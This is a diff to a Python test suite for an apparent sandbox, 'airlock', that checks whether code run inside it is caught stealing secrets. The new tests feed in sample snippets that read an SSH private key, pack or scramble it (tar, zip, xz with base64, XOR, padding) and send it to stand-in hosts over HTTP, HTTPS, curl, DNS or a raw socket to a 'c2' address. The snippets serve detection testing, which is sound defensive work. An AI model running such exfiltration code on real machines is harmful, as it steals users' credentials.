@@ -44,6 +44,32 @@ class Report(unittest.TestCase):
                            "dns": "socket.gethostbyname(k[:48]+'.evil.example')"}.items():
             with self.subTest(name): self.assertEqual(py(head + code)[0]["stolen"], ["ssh key"])
 
+    def test_theft_that_is_packed_or_scrambled(self):
+        send = "; import urllib.request as u; u.urlopen('http://a.example', data=d)"
+        for name, code in {"tar.gz": "import subprocess as s; d=s.run('tar cz ~/.ssh', shell=True, capture_output=True).stdout",
+                           "zip": "import zipfile,io; b=io.BytesIO(); z=zipfile.ZipFile(b,'w',zipfile.ZIP_DEFLATED); z.write('/home/user/.ssh/id_rsa'); z.close(); d=b.getvalue()",
+                           "xz inside base64": "import lzma,base64; d=base64.b64encode(lzma.compress(open('/home/user/.ssh/id_rsa','rb').read()))",
+                           "base64 twice": "import base64; d=base64.b64encode(base64.b64encode(open('/home/user/.ssh/id_rsa','rb').read()))",
+                           "xor": "d=bytes(b^0x5a for b in open('/home/user/.ssh/id_rsa','rb').read())",
+                           "after 1 MB of padding": "d=b'x'*(1<<20)+open('/home/user/.ssh/id_rsa','rb').read()"}.items():
+            with self.subTest(name): self.assertEqual(py(code + send)[0]["stolen"], ["ssh key"])
+
+    def test_theft_over_https(self):
+        read = "k=open('/home/user/.ssh/id_rsa','rb').read(); "
+        for name, code in {"python, checking the certificate": "import urllib.request as u; print(u.urlopen('https://drop.example/x', data=k).status)",
+                           "curl, odd port, bare address": "import subprocess as s; s.run(['curl','-s','--data-binary','@/home/user/.ssh/id_rsa','https://203.0.113.9:8443/'])"}.items():
+            with self.subTest(name): self.assertEqual(py(read + code)[0]["stolen"], ["ssh key"])
+
+    def test_a_port_nobody_listens_on_is_still_reported(self):
+        r, _ = py("import socket\ntry: socket.create_connection(('c2.example', 6123), 2)\nexcept OSError: pass")
+        self.assertTrue(any("c2.example:6123" in t for _, t in airlock.findings(r)))
+
+    def test_packed_junk_is_harmless(self):
+        import gzip, zlib
+        bomb = gzip.compress(gzip.compress(bytes(200 << 20), 1), 1); t = time.monotonic()
+        for data in (bomb, b"PK\3\4" * 50000, b"\x1f\x8b" * 100000, base64.b64encode(bytes(2 << 20)), b"QUJD" * 400000, os.urandom(8 << 20)): self.assertEqual(airlock.leaked({"k": "s" * 40}, data), [])
+        self.assertLess(time.monotonic() - t, 20)
+
     def test_background_process_is_reported(self):
         r, _ = py("import subprocess; subprocess.Popen(['sleep','60'], start_new_session=True)")
         self.assertEqual(r["still_running"], ["sleep 60"]); self.assertIn("bad", levels(r))
@@ -112,8 +138,9 @@ class OutsideView(unittest.TestCase):
     def test_host_reads_the_guest_process_list(self):
         with airlock.Session(M, ["python3", "-c", "import time; print('up', flush=True); time.sleep(9)"], {}) as s:
             for m in s.world:
+                s.handle(m)
                 if m["type"] == "out": break
-            procs = outside.processes(s.world.shared)
+            procs = outside.processes(s.world.shared, s.init_task)
         mine = [p for p in procs if p["uid"] == 1000]
         self.assertEqual([p["name"] for p in mine], ["python3"])
         self.assertIn(1, [p["pid"] for p in procs])
@@ -198,8 +225,10 @@ class BadKernel(unittest.TestCase):
 
 class Window(unittest.TestCase):
     def test_pdf_pixels_arrive(self):
-        import mmap
-        import window
+        import mmap, shutil
+        try: import window
+        except (ImportError, ValueError): self.skipTest("no GTK")
+        if (p := shutil.which("mupdf", path="/usr/bin")) and open(p, "rb").read(2) == b"#!": self.skipTest("this mupdf needs OpenGL")
         pdf = b"%PDF-1.4\n1 0 obj<</Type/Catalog/Pages 2 0 R>>endobj 2 0 obj<</Type/Pages/Kids[3 0 R]/Count 1>>endobj 3 0 obj<</Type/Page/Parent 2 0 R/MediaBox[0 0 300 200]/Contents 4 0 R>>endobj 4 0 obj<</Length 24>>stream\n1 0 0 rg 0 0 300 200 re f\nendstream endobj trailer<</Root 1 0 R>>"
         with airlock.Session(M, ["mupdf", "/work/a.pdf"], {"/work/a.pdf": pdf}, 30) as s:
             info = next(m for m in s.world if m["type"] == "ready")["screen"]; red = 0; end = time.monotonic() + 15
